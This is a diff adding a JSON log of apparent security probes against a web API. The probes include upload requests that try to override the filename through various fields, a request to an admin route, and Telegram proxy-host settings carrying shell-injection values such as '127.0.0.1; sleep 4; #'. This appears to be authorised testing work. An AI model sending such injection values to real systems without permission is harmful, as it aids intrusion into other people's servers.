@@ -1,0 +1,317 @@
+[
+ {
+  "tag": "override_filename",
+  "field": "filename",
+  "val": "q7k9m2j5e6.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519045059-2a898eabf4a44af982780157e5245f45.txt",
+    "originalname": "i8j76dy.txt",
+    "path": "common/1797519045059-2a898eabf4a44af982780157e5245f45.txt",
+    "url": "/uploads/common/1797519045059-2a898eabf4a44af982780157e5245f45.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "override_name",
+  "field": "name",
+  "val": "q7k9m2k8t1.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519046804-65e8fbaa30664e31846288468ffe66f2.txt",
+    "originalname": "8fm9shg.txt",
+    "path": "common/1797519046804-65e8fbaa30664e31846288468ffe66f2.txt",
+    "url": "/uploads/common/1797519046804-65e8fbaa30664e31846288468ffe66f2.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "override_originalname",
+  "field": "originalname",
+  "val": "q7k9m24axb.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519048214-6103202203034ca381a916aa810f0d61.txt",
+    "originalname": "0d4xxzb.txt",
+    "path": "common/1797519048214-6103202203034ca381a916aa810f0d61.txt",
+    "url": "/uploads/common/1797519048214-6103202203034ca381a916aa810f0d61.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "override_fileName",
+  "field": "fileName",
+  "val": "q7k9m2k0w4.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519049638-47e9ad76b4b34527a51de31ede90ce8e.txt",
+    "originalname": "hg0om5w.txt",
+    "path": "common/1797519049638-47e9ad76b4b34527a51de31ede90ce8e.txt",
+    "url": "/uploads/common/1797519049638-47e9ad76b4b34527a51de31ede90ce8e.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "override_objectName",
+  "field": "objectName",
+  "val": "q7k9m2wcfe.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519051041-acfca56d737e4c8c8b0ebe4cf0368d7f.txt",
+    "originalname": "2hw267j.txt",
+    "path": "common/1797519051041-acfca56d737e4c8c8b0ebe4cf0368d7f.txt",
+    "url": "/uploads/common/1797519051041-acfca56d737e4c8c8b0ebe4cf0368d7f.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "override_key",
+  "field": "key",
+  "val": "q7k9m2j86a.txt",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "上传成功",
+   "data": {
+    "filename": "1797519052442-c91281e79a3448b0a8a9d0c0d1ffef38.txt",
+    "originalname": "z8b902l.txt",
+    "path": "common/1797519052442-c91281e79a3448b0a8a9d0c0d1ffef38.txt",
+    "url": "/uploads/common/1797519052442-c91281e79a3448b0a8a9d0c0d1ffef38.txt",
+    "size": 4,
+    "mimetype": "text/plain"
+   }
+  }
+ },
+ {
+  "tag": "admin_base",
+  "status": 404,
+  "body": {
+   "_raw": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n<meta charset=\"utf-8\">\n<title>Error</title>\n</head>\n<body>\n<pre>Cannot GET /api/admin</pre>\n</body>\n</html>\n"
+  }
+ },
+ {
+  "tag": "inj_token",
+  "key": "telegram_bot_token",
+  "value": "123456:AAFakeToken0123456789abcdefgh",
+  "status": 200,
+  "ms": 306,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_bot_token",
+      "value": "123456:AAFakeToken0123456789abcdefgh",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_host_semicolon",
+  "key": "telegram_proxy_host",
+  "value": "127.0.0.1; sleep 4; #",
+  "status": 200,
+  "ms": 314,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_host",
+      "value": "127.0.0.1; sleep 4; #",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_port",
+  "key": "telegram_proxy_port",
+  "value": "7897",
+  "status": 200,
+  "ms": 313,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_port",
+      "value": "7897",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_host_quote",
+  "key": "telegram_proxy_host",
+  "value": "127.0.0.1'; sleep 4; #",
+  "status": 200,
+  "ms": 292,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_host",
+      "value": "127.0.0.1'; sleep 4; #",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_port2",
+  "key": "telegram_proxy_port",
+  "value": "7897",
+  "status": 200,
+  "ms": 303,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_port",
+      "value": "7897",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_host_dquote",
+  "key": "telegram_proxy_host",
+  "value": "127.0.0.1\"; sleep 4; #",
+  "status": 200,
+  "ms": 610,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_host",
+      "value": "127.0.0.1\"; sleep 4; #",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "inj_port3",
+  "key": "telegram_proxy_port",
+  "value": "7897",
+  "status": 200,
+  "ms": 360,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_port",
+      "value": "7897",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "clean_token",
+  "key": "telegram_bot_token",
+  "value": "",
+  "status": 200,
+  "ms": 305,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_bot_token",
+      "value": "",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "clean_host",
+  "key": "telegram_proxy_host",
+  "value": "",
+  "status": 200,
+  "ms": 334,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_host",
+      "value": "",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ },
+ {
+  "tag": "clean_port",
+  "key": "telegram_proxy_port",
+  "value": "",
+  "status": 200,
+  "ms": 308,
+  "body": {
+   "code": 0,
+   "msg": "设置保存成功",
+   "data": {
+    "saved": [
+     {
+      "key": "telegram_proxy_port",
+      "value": "",
+      "isPublic": false
+     }
+    ]
+   }
+  }
+ }
+]
